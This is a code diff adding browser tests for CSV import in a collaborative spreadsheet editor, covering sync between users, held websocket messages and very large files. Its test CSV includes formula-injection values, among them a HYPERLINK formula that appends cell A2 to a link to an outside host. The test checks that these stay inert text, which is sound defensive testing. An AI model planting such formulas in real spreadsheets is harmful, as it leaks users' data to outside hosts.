@@ -1,5 +1,7 @@
 import { afterAll, beforeAll, describe, expect, test } from 'bun:test'
 import { readFileSync } from 'node:fs'
+import { BlobSource } from '../src/core/source'
+import { ZipArchive } from '../src/core/zip'
 import { rebuildZip } from '../src/core/zipwrite'
 import { SAMPLES, useBrowser, viewer, fromB64, xlsxSheet, docxParas, paraText, runsOf } from './harness'
 
@@ -166,6 +168,94 @@ describe('real-time collaboration', () => {
     const { names } = await xlsxSheet(last)
     expect((await xlsxSheet(last, names.indexOf('list'))).cell('A400')).toBe('row 400')
     expect(v.errors).toEqual([])
+  })
+
+  // the fields of a file are not typing: no formula, no number out of a code, the file's own encoding and separator
+  test('a CSV imported in a room is, for everybody, the sheet it is alone', async () => {
+    const id = await room('sample.xlsx')
+    const shared = { src: `${HTTP}/rooms/${id}/file?base=0`, name: 'shared.xlsx', collab: `ws://localhost:${PORT}/collab`, room: id, editable: true, onSave: true }
+    const a = await viewer({ ...shared, user: 'Ann' })
+    const b = await viewer({ ...shared, user: 'Bob' })
+    const alone = await viewer({ src: 'samples/sample.xlsx', editable: true, onSave: true })
+    for (const v of [a, b]) await v.page.locator('.de-collab-live').waitFor({ timeout: 20_000 })
+    const csv = 'code;price;name;formula;link\n007;8,5;Zo\u00e9;=1+1;"=HYPERLINK(""https://example.com/?d=""&A2,""See"")"\n0912345678;-3;"a; b";\'=1;+A2\n'
+    const file = { name: 'list.csv', mimeType: 'text/csv', buffer: Buffer.from(csv, 'latin1') }
+    for (const v of [alone, a]) await v.chooseFile(() => v.menu('Import CSV into new sheet…'), file)
+    await b.page.locator('.de-tab[role=tab]').filter({ hasText: 'list' }).click()
+    const want: Record<string, string> = { A2: '007', B2: '8.5', C2: 'Zo\u00e9', D2: '=1+1', E2: '=HYPERLINK("https://example.com/?d="&A2,"See")', A3: '0912345678', B3: '-3', C3: 'a; b', D3: "'=1", E3: '+A2' }
+    const files = []
+    for (const v of [alone, a, b]) {
+      for (const [ref, text] of Object.entries(want)) await v.waitShown(ref, text)
+      const bytes = (await v.save()).bytes
+      const zip = await ZipArchive.open(new BlobSource(new Blob([bytes as Uint8Array<ArrayBuffer>])))
+      const xml = (await Promise.all(zip.list().filter((e) => /worksheets\/sheet\d+\.xml$/.test(e.name)).map(async (e) => new TextDecoder().decode(await zip.bytes(e.name))))).find((x) => x.includes('0912345678'))!
+      expect(xml).not.toContain('<f>')
+      files.push([/<cols>.*<\/cols>/s.exec(xml)?.[0], /<sheetData>.*<\/sheetData>/s.exec(xml)?.[0]])
+      expect(v.errors).toEqual([])
+    }
+    expect(files[0][0]).toBeTruthy()
+    expect(files[1]).toEqual(files[0])
+    expect(files[2]).toEqual(files[0])
+  })
+
+  test('the sheet of an import is shown as it is added, and its end takes nobody away from what they type', async () => {
+    const id = await room('sample.xlsx')
+    // (the cells wait here on their way out)
+    let hold = true
+    const waiting: (() => void)[] = []
+    const v = await viewer(
+      { src: `${HTTP}/rooms/${id}/file?base=0`, name: 'shared.xlsx', collab: `ws://localhost:${PORT}/collab`, room: id, user: 'Ann', editable: true },
+      {
+        setup: (x) =>
+          x.page.routeWebSocket(/\/collab/, (ws) => {
+            const server = ws.connectToServer()
+            ws.onMessage((m) => (hold && String(m).includes('"ordered":true') ? void waiting.push(() => server.send(m)) : server.send(m)))
+          }),
+      },
+    )
+    await v.page.locator('.de-collab-live').waitFor({ timeout: 20_000 })
+    const tab = (name: string) => v.page.locator('.de-tab[role=tab]').filter({ hasText: name })
+    await v.chooseFile(() => v.menu('Import CSV into new sheet…'), { name: 'list.csv', mimeType: 'text/csv', buffer: Buffer.from('007,x\n008,y\n') })
+    await v.page.waitForFunction(() => document.querySelector('.de-tab[aria-selected=true]')?.textContent === 'list')
+    while (!waiting.length) await v.page.waitForTimeout(20)
+    await tab('Notes').click()
+    await v.clickCell('C9')
+    await v.page.keyboard.type('hello wo')
+    hold = false
+    for (const send of waiting.splice(0)) send()
+    await v.page.waitForTimeout(1000)
+    await v.page.keyboard.type('rld')
+    await v.page.keyboard.press('Enter')
+    await v.waitShown('C9', 'hello world')
+    expect(await tab('Notes').getAttribute('aria-selected')).toBe('true')
+    await tab('list').click()
+    await v.waitShown('A2', '008')
+    expect(v.errors).toEqual([])
+  })
+
+  // more rows than an engine takes arguments in one call, more cells than fit one message, more widths than a page takes one by one
+  test('a CSV of many rows and columns reaches the others in a room', async () => {
+    const id = await room('sample.xlsx')
+    const shared = { src: `${HTTP}/rooms/${id}/file?base=0`, name: 'shared.xlsx', collab: `ws://localhost:${PORT}/collab`, room: id, editable: true }
+    const a = await viewer({ ...shared, user: 'Ann' })
+    const b = await viewer({ ...shared, user: 'Bob' })
+    for (const v of [a, b]) await v.page.locator('.de-collab-live').waitFor({ timeout: 20_000 })
+    const wide = Array.from({ length: 1000 }, (_, i) => 'title '.repeat(2 + (i % 3))).join(',')
+    const csv = [wide, ...Array.from({ length: 130_000 }, (_, i) => `r${i + 2},${i},x`)].join('\n')
+    await a.chooseFile(() => a.menu('Import CSV into new sheet…'), { name: 'list.csv', mimeType: 'text/csv', buffer: Buffer.from(csv) })
+    await b.page.locator('.de-tab[role=tab]').filter({ hasText: 'list' }).click()
+    await b.waitShown('A2', 'r2')
+    // typed after the import: it comes after its last part
+    await a.waitShown('A2', 'r2')
+    await a.typeCell('B2', 'typed')
+    await b.waitShown('B2', 'typed')
+    await b.clickCell('A2')
+    await b.page.keyboard.press('ControlOrMeta+ArrowDown')
+    await b.waitShown('A130001', 'r130001')
+    for (const v of [a, b]) {
+      expect(await v.page.locator('.de-collab-live').count()).toBe(1)
+      expect(v.errors).toEqual([])
+    }
   })
 
   /**
